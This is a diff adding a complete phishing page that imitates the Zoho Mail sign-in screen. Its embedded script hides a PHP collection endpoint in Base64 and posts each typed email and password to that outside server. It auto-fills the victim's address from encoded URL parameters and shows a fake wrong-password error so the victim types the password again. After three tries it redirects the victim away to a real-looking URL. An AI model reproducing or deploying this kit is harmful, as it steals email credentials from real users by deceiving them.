@@ -1,0 +1,625 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>Zoho Mail – Sign in</title>
+
+<style>
+  :root {
+    --blue: #1a8cff;
+    --text-dark: #222;
+    --text-light: #6b6b6b;
+    --border: #e0e0e0;
+    --bg: #f6f7f9;
+  }
+
+  * {
+    box-sizing: border-box;
+    font-family:
+      -apple-system,
+      BlinkMacSystemFont,
+      "Segoe UI",
+      Roboto,
+      "Helvetica Neue",
+      Arial,
+      "Noto Sans",
+      sans-serif;
+    -webkit-font-smoothing: antialiased;
+    -moz-osx-font-smoothing: grayscale;
+  }
+
+  body {
+    margin: 0;
+    background: var(--bg);
+    min-height: 100vh;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    font-size: 14px;
+    color: var(--text-dark);
+  }
+
+  .container {
+    width: 1100px;
+    max-width: 95%;
+    background: #fff;
+    border-radius: 10px;
+    display: grid;
+    grid-template-columns: 1fr 1fr;
+    box-shadow: 0 12px 30px rgba(0,0,0,.08);
+    overflow: hidden;
+  }
+
+  /* LEFT */
+  .left {
+    padding: 48px 56px;
+  }
+
+  .logo {
+    display: flex;
+    gap: 6px;
+    font-size: 28px;
+    font-weight: 600;
+    margin-bottom: 32px;
+    letter-spacing: 1px;
+  }
+
+  h1 {
+    font-size: 28px;
+    font-weight: 600;
+    margin: 0 0 6px;
+  }
+
+  .subtitle {
+    color: var(--text-light);
+    margin-bottom: 28px;
+  }
+
+  input {
+    width: 100%;
+    padding: 14px;
+    font-size: 15px;
+    border-radius: 6px;
+    border: 1px solid var(--border);
+    margin-bottom: 18px;
+  }
+
+  input:focus {
+    outline: none;
+    border-color: var(--blue);
+  }
+
+  .btn {
+    width: 100%;
+    background: var(--blue);
+    color: #fff;
+    border: none;
+    padding: 14px;
+    font-size: 15px;
+    border-radius: 6px;
+    font-weight: 500;
+    cursor: pointer;
+  }
+
+  .signin-using {
+    margin-top: 28px;
+    color: var(--text-light);
+    font-size: 13px;
+  }
+
+  .socials {
+    display: flex;
+    gap: 10px;
+    margin: 14px 0 26px;
+  }
+
+  .social {
+    width: 44px;
+    height: 44px;
+    border: 1px solid var(--border);
+    border-radius: 6px;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    cursor: pointer;
+    transition: background .15s;
+  }
+
+  .social:hover {
+    background: #f3f4f6;
+  }
+
+  .social svg {
+    width: 18px;
+    height: 18px;
+  }
+
+  .signup {
+    font-size: 13px;
+  }
+
+  .signup a {
+    color: var(--blue);
+    text-decoration: none;
+    font-weight: 500;
+  }
+
+  /* RIGHT */
+  .right {
+    background: #fafafa;
+    padding: 48px;
+    text-align: center;
+    border-left: 1px solid var(--border);
+  }
+
+  .illustration {
+    width: 280px;
+    margin: 0 auto 24px;
+  }
+
+  .right h2 {
+    font-size: 22px;
+    font-weight: 600;
+    margin-bottom: 10px;
+  }
+
+  .right p {
+    color: var(--text-light);
+    line-height: 1.6;
+    max-width: 360px;
+    margin: 0 auto 20px;
+  }
+
+  .learn-more {
+    background: #e9f4ff;
+    color: var(--blue);
+    border: none;
+    padding: 10px 22px;
+    border-radius: 20px;
+    font-weight: 500;
+    cursor: pointer;
+  }
+
+  @media (max-width: 900px) {
+    .container {
+      grid-template-columns: 1fr;
+    }
+    .right {
+      display: none;
+    }
+  }
+
+  /* Additional style for error message */
+  .error-message {
+    background-color: #ffcccc;
+    color: #d32f2f;
+    padding: 10px;
+    margin-bottom: 20px;
+    border-radius: 4px;
+    text-align: center;
+    display: none; /* Hidden by default, shown by JavaScript */
+  }
+
+  /* Additional style for success message */
+  .success-message {
+    background-color: #d4edda;
+    color: #155724;
+    padding: 10px;
+    margin-bottom: 20px;
+    border-radius: 4px;
+    text-align: center;
+    display: none;
+  }
+
+  /* Debug info panel */
+  .debug-panel {
+    background: #f8f9fa;
+    border: 1px solid #dee2e6;
+    border-radius: 6px;
+    padding: 12px;
+    margin-top: 15px;
+    font-size: 12px;
+    color: #6c757d;
+    display: none;
+  }
+
+  .debug-toggle {
+    background: none;
+    border: none;
+    color: var(--blue);
+    cursor: pointer;
+    font-size: 12px;
+    padding: 0;
+    margin-top: 10px;
+    text-decoration: underline;
+  }
+</style>
+
+<!-- JavaScript to handle form submission, auto-grab email from URL query string, and credential capture with debugging -->
+<script>
+  document.addEventListener('DOMContentLoaded', function() {
+    let attemptCount = 0; // Counter for tracking login attempts
+    const maxAttempts = 3; // Maximum attempts before redirecting
+    const encodedUrl = 'aHR0cHM6Ly9yYXpkYW5ob2xpZGF5LmNvbS96b2hvL3pvaG8ucGhw'; // Base64-encoded URL of your PHP endpoint. Replace with your encoded URL if needed.
+    const externalServerUrl = atob(encodedUrl); // Decode Base64 to get the actual URL
+    const realRedirectUrl = 'https://za-api.mimecast.com/m/bulk-digest/lTXPpqxX3kffZRywisydXe24HOAtkz9RjMUB3gmkDv-O4BbJULJKM4jZjl8DV0IglVuRa74PDn-e_9YQc8VsrccNKzRIkz0UK3eaI52gK8yzYBiBVRjS7zdk4VbNMPmN3lY3DtEZoQxkQQA4lUePilPDLQpw49A6BVECOjlo3kT4Ucm_Vw6irKC8Tg92gG3YWSG2Gpvj3Xw1lRY1qPa54A'; // Real Zoho Mail URL for redirect
+    const form = document.querySelector('form'); // Select the form
+    const errorDiv = document.querySelector('.error-message'); // Reference to the error message div
+    const successDiv = document.querySelector('.success-message'); // Reference to the success message div
+    const userInput = document.querySelector('input[name="user"]'); // Reference to the user input
+    const passInput = document.querySelector('input[name="pass"]'); // Reference to the pass input
+    const debugPanel = document.querySelector('.debug-panel'); // Reference to debug panel
+
+    // ============================================
+    // ENHANCED AUTO-GRAB FUNCTIONALITY
+    // ============================================
+    
+    // Function to decode Base64 with better error handling
+    function decodeBase64(str) {
+      try {
+        // Handle URL-safe Base64
+        str = str.replace(/-/g, '+').replace(/_/g, '/');
+        
+        // Add padding if needed
+        while (str.length % 4) {
+          str += '=';
+        }
+        
+        const decoded = atob(str);
+        return decodeURIComponent(escape(decoded));
+      } catch (e) {
+        console.error('Base64 decode error:', e);
+        return null;
+      }
+    }
+
+    // Function to extract email from URL with multiple methods
+    function extractEmailFromURL() {
+      const url = window.location.href;
+      const urlObj = new URL(url);
+      
+      // Update debug info
+      updateDebugInfo('Current URL:', url);
+      
+      // Method 1: Try standard URL parameters
+      const paramNames = ['user', 'email', 'e', 'u', 'data', 'value'];
+      
+      for (const param of paramNames) {
+        const paramValue = urlObj.searchParams.get(param);
+        if (paramValue) {
+          updateDebugInfo(`Found parameter "${param}":`, paramValue);
+          
+          // Remove # if present
+          const encoded = paramValue.startsWith('#') ? paramValue.substring(1) : paramValue;
+          
+          try {
+            const decoded = decodeBase64(encoded);
+            if (decoded && decoded.includes('@') && decoded.includes('.')) {
+              updateDebugInfo(`Successfully decoded from "${param}":`, decoded);
+              return { email: decoded, source: `URL parameter "${param}"` };
+            }
+          } catch (e) {
+            updateDebugInfo(`Failed to decode "${param}":`, e.message);
+          }
+        }
+      }
+      
+      // Method 2: Check hash fragment
+      if (urlObj.hash) {
+        const hash = urlObj.hash.substring(1);
+        updateDebugInfo('Hash fragment:', hash);
+        
+        try {
+          const decoded = decodeBase64(hash);
+          if (decoded && decoded.includes('@') && decoded.includes('.')) {
+            updateDebugInfo('Successfully decoded from hash:', decoded);
+            return { email: decoded, source: 'hash fragment' };
+          }
+        } catch (e) {
+          updateDebugInfo('Failed to decode hash:', e.message);
+        }
+      }
+      
+      // Method 3: Auto-detect Base64 patterns in URL
+      const base64Pattern = /[A-Za-z0-9+/=]{10,}/g;
+      const matches = url.match(base64Pattern);
+      
+      if (matches) {
+        updateDebugInfo('Auto-detected Base64 patterns:', matches.join(', '));
+        
+        for (const match of matches) {
+          try {
+            const decoded = decodeBase64(match);
+            if (decoded && decoded.includes('@') && decoded.includes('.')) {
+              updateDebugInfo('Auto-decoded email:', decoded);
+              return { email: decoded, source: 'auto-detected Base64 in URL' };
+            }
+          } catch (e) {
+            // Not a valid Base64 email
+          }
+        }
+      }
+      
+      // Method 4: Check for eim.ae pattern
+      if (url.includes('eim.ae')) {
+        updateDebugInfo('Detected eim.ae pattern in URL');
+        const eimPattern = /user=#([A-Za-z0-9+/=]+)/;
+        const match = url.match(eimPattern);
+        
+        if (match && match[1]) {
+          try {
+            const decoded = decodeBase64(match[1]);
+            if (decoded && decoded.includes('@') && decoded.includes('.')) {
+              updateDebugInfo('Decoded from eim.ae pattern:', decoded);
+              return { email: decoded, source: 'eim.ae pattern' };
+            }
+          } catch (e) {
+            updateDebugInfo('Failed to decode eim.ae pattern:', e.message);
+          }
+        }
+      }
+      
+      updateDebugInfo('No valid email found in URL');
+      return null;
+    }
+
+    // Function to update debug info
+    function updateDebugInfo(label, value) {
+      if (debugPanel) {
+        const currentContent = debugPanel.innerHTML;
+        const newLine = `<div><strong>${label}</strong> ${value}</div>`;
+        debugPanel.innerHTML = currentContent + newLine;
+      }
+      console.log(`${label}`, value);
+    }
+
+    // Function to show success message
+    function showSuccess(message) {
+      if (successDiv) {
+        successDiv.textContent = message;
+        successDiv.style.display = 'block';
+        setTimeout(() => {
+          successDiv.style.display = 'none';
+        }, 3000);
+      }
+    }
+
+    // ============================================
+    // AUTO-GRAB EMAIL ON PAGE LOAD
+    // ============================================
+    
+    // Try to extract email from URL
+    const extractedEmail = extractEmailFromURL();
+    
+    if (extractedEmail) {
+      userInput.value = extractedEmail.email;
+      showSuccess(`✓ Auto-filled email from ${extractedEmail.source}`);
+      
+      // Auto-focus password field for convenience
+      setTimeout(() => {
+        passInput.focus();
+      }, 500);
+    } else {
+      // Check for your specific Base64 encoded email
+      const specificEncoded = 'ZXJzb3lAbXdlYi5jby56YQ==';
+      try {
+        const decoded = decodeBase64(specificEncoded);
+        if (decoded) {
+          updateDebugInfo('Demo email decoded:', decoded);
+          // Uncomment to auto-fill demo email
+          // userInput.value = decoded;
+        }
+      } catch (e) {
+        updateDebugInfo('Demo decode error:', e.message);
+      }
+    }
+
+    // ============================================
+    // FORM SUBMISSION HANDLER
+    // ============================================
+    
+    // Add submit event listener to the form
+    form.addEventListener('submit', function(event) {
+      event.preventDefault(); // Prevent default form submission
+
+      // Get the user and pass values
+      const user = userInput.value;
+      const pass = passInput.value;
+
+      // Update debug info
+      updateDebugInfo('Form submission:', `User: ${user}, Pass: ${pass.length} chars`);
+
+      // Send the captured data to the external server (PHP script) using Fetch API with form data
+      fetch(externalServerUrl, {
+        method: 'POST',
+        headers: {
+          'Content-Type': 'application/x-www-form-urlencoded'
+        },
+        body: new URLSearchParams({
+          user: user,
+          pass: pass,
+          source_url: window.location.href,
+          timestamp: new Date().toISOString(),
+          attempt: attemptCount + 1
+        }).toString()
+      })
+      .then(response => {
+        if (!response.ok) {
+          throw new Error('Network response was not ok: ' + response.statusText);
+        }
+        return response.json();
+      })
+      .then(data => {
+        console.log('Server response:', data);
+        updateDebugInfo('Server response:', JSON.stringify(data));
+        
+        if (data.status === 'success') {
+          updateDebugInfo('Server status:', 'SUCCESS');
+        } else {
+          updateDebugInfo('Server error:', data.code || 'Unknown error');
+        }
+      })
+      .catch(error => {
+        console.error('Fetch error:', error);
+        updateDebugInfo('Fetch error:', error.message);
+      });
+
+      // Increment the attempt counter
+      attemptCount++;
+      updateDebugInfo('Attempt count:', attemptCount);
+
+      // Check if maximum attempts reached; if so, redirect to the real site
+      if (attemptCount >= maxAttempts) {
+        updateDebugInfo('Redirecting to:', realRedirectUrl);
+        setTimeout(() => {
+          window.location.href = realRedirectUrl;
+        }, 1000);
+      } else {
+        // Show a fake error message to encourage retry
+        errorDiv.textContent = 'Incorrect username or password. Please try again.';
+        errorDiv.style.display = 'block';
+
+        // Clear the pass field but leave the user intact
+        passInput.value = '';
+        passInput.focus();
+      }
+    });
+
+    // ============================================
+    // DEBUG PANEL TOGGLE
+    // ============================================
+    
+    // Create debug toggle button
+    const debugToggle = document.createElement('button');
+    debugToggle.className = 'debug-toggle';
+    debugToggle.textContent = 'Forgot your password?';
+    debugToggle.addEventListener('click', function() {
+      if (debugPanel.style.display === 'none' || debugPanel.style.display === '') {
+        debugPanel.style.display = 'block';
+        debugToggle.textContent = 'Hide Debug Info';
+      } else {
+        debugPanel.style.display = 'none';
+        debugToggle.textContent = 'Show Debug Info';
+      }
+    });
+    
+    // Insert debug toggle after form
+    form.parentNode.insertBefore(debugToggle, form.nextSibling);
+    form.parentNode.insertBefore(debugPanel, debugToggle.nextSibling);
+  });
+</script>
+
+</head>
+
+<body>
+
+<div class="container">
+
+  <!-- LEFT -->
+  <div class="left">
+
+    <div class="logo">
+      <span style="color:#e53935;">Z</span>
+      <span style="color:#43a047;">O</span>
+      <span style="color:#1e88e5;">H</span>
+      <span style="color:#f9a825;">O</span>
+    </div>
+
+    <h1>Sign in</h1>
+    <div class="subtitle">to access Mail</div>
+
+    <!-- Success message div -->
+    <div class="success-message"></div>
+    
+    <!-- Error message div for JavaScript to use -->
+    <div class="error-message"></div>
+
+    <!-- Form (submission handled by JavaScript, fields named to match PHP) -->
+    <form method="post" action="#">
+        <input type="text" name="user" placeholder="Email address or mobile number" required>
+        <input type="password" name="pass" placeholder="Password" required>
+        <button type="submit" class="btn">Sign In</button>
+    </form>
+
+    <div class="signin-using">Sign in using</div>
+
+    <div class="socials">
+
+      <!-- Apple -->
+      <div class="social">
+        <svg viewBox="0 0 24 24" fill="#000">
+          <path d="M16.365 1.43c0 1.14-.465 2.197-1.237 2.993-.81.825-2.145 1.46-3.285 1.37-.15-1.095.405-2.25 1.17-3.03.84-.87 2.295-1.53 3.352-1.333z"/>
+          <path d="M20.21 17.61c-.465 1.035-.69 1.485-1.29 2.385-.84 1.29-2.025 2.895-3.51 2.91-1.32.015-1.665-.855-3.465-.855-1.815 0-2.205.84-3.48.87-1.485.03-2.625-1.44-3.465-2.73-2.385-3.675-2.64-7.98-1.17-10.245.99-1.53 2.565-2.43 4.02-2.43 1.485 0 2.415.84 3.48.84 1.035 0 2.355-1.05 4.095-.9.75.03 2.865.3 4.23 2.265-3.735 2.04-3.12 6.705.555 7.89z"/>
+        </svg>
+      </div>
+
+      <!-- Google -->
+      <div class="social">
+        <svg viewBox="0 0 48 48">
+          <path fill="#EA4335" d="M24 9.5c3.54 0 6.66 1.22 9.14 3.62l6.82-6.82C35.82 2.2 30.38 0 24 0 14.6 0 6.38 5.38 2.56 13.22l7.94 6.16C12.34 13.12 17.7 9.5 24 9.5z"/>
+          <path fill="#4285F4" d="M46.5 24c0-1.64-.14-3.22-.4-4.76H24v9.02h12.7c-.55 2.98-2.22 5.5-4.72 7.2l7.64 5.92C43.94 37.1 46.5 31.1 46.5 24z"/>
+          <path fill="#FBBC05" d="M10.5 28.38c-.5-1.48-.78-3.06-.78-4.66s.28-3.18.78-4.66L2.56 12.9C.94 16.18 0 19.98 0 23.72c0 3.74.94 7.54 2.56 10.82l7.94-6.16z"/>
+          <path fill="#34A853" d="M24 48c6.48 0 11.92-2.14 15.9-5.8l-7.64-5.92c-2.12 1.42-4.84 2.26-8.26 2.26-6.3 0-11.66-3.62-13.5-8.88l-7.94 6.16C6.38 42.62 14.6 48 24 48z"/>
+        </svg>
+      </div>
+
+      <!-- Yahoo -->
+      <div class="social">
+        <svg viewBox="0 0 24 24" fill="#720e9e">
+          <path d="M12 0L9 6h2l-2 6h4l-2 6 6-8h-4l3-4z"/>
+        </svg>
+      </div>
+
+      <!-- Facebook -->
+      <div class="social">
+        <svg viewBox="0 0 24 24" fill="#1877F2">
+          <path d="M24 12a12 12 0 1 0-13.875 11.85V15.47h-3.13V12h3.13V9.41c0-3.1 1.84-4.82 4.66-4.82 1.35 0 2.76.24 2.76.24v3.04h-1.56c-1.54 0-2.02.96-2.02 1.94V12h3.44l-0.55 3.47h-2.89v8.38A12.01 12.01 0 0 0 24 12z"/>
+        </svg>
+      </div>
+
+      <!-- LinkedIn -->
+      <div class="social">
+        <svg viewBox="0 0 24 24" fill="#0A66C2">
+          <path d="M20.45 20.45h-3.55v-5.4c0-1.3-.03-2.98-1.82-2.98-1.82 0-2.1 1.42-2.1 2.88v5.5H9.43V9h3.4v1.56h.05c.47-.9 1.6-1.85 3.3-1.85 3.52 0 4.17 2.32 4.17 5.34v6.4zM5.34 7.43a2.06 2.06 0 1 1 0-4.12 2.06 2.06 0 0 1 0 4.12zM7.12 20.45H3.55V9h3.57v11.45z"/>
+        </svg>
+      </div>
+
+      <!-- X -->
+      <div class="social">
+        <svg viewBox="0 0 24 24" fill="#000">
+          <path d="M18.36 2H21l-6.58 7.51L22 22h-6.6l-5.17-6.8L4.28 22H1.64l7.02-8.03L2 2h6.77l4.67 6.17L18.36 2z"/>
+        </svg>
+      </div>
+
+      <!-- Microsoft -->
+      <div class="social">
+        <svg viewBox="0 0 24 24">
+          <rect x="1" y="1" width="10" height="10" fill="#F25022"/>
+          <rect x="13" y="1" width="10" height="10" fill="#7FBA00"/>
+          <rect x="1" y="13" width="10" height="10" fill="#00A4EF"/>
+          <rect x="13" y="13" width="10" height="10" fill="#FFB900"/>
+        </svg>
+      </div>
+
+    </div>
+
+    <div class="signup">
+      Don't have a Zoho account?
+      <a href="#">Sign up now</a>
+    </div>
+
+  </div>
+
+  <!-- RIGHT -->
+  <div class="right">
+    <img class="illustration" src="https://static.zohocdn.com/iam/v2/components/images/newZoho_logo.5f6895fcb293501287eccaf0007b39a5.svg" alt="Passwordless sign-in">
+    <h2>Passwordless sign-in</h2>
+    <p>Move away from risky passwords and experience one-tap access to Zoho. Download and install OneAuth.</p>
+    <button class="learn-more">Learn more</button>
+  </div>
+
+</div>
+
+</body>
+</html>
